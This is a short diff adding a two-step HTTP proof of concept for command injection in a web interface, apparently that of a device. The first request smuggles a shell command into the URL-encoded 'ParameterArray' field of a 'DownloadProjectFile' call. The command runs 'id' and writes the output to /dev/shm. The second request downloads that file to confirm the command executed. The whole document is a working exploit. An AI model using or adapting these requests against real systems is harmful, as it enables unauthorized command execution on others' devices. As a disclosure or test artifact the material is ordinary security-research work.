@@ -1,0 +1,7 @@
+GET /CGI?RestApi=DownloadProjectFile&ParameterArray=x%3Bid%3E%2Fdev%2Fshm%2Fpoc%3B HTTP/1.1
+Host: <host>
+Connection: close
+
+[Step 2] GET /DownloadFile/poc HTTP/1.1
+Host: <host>
+Connection: close
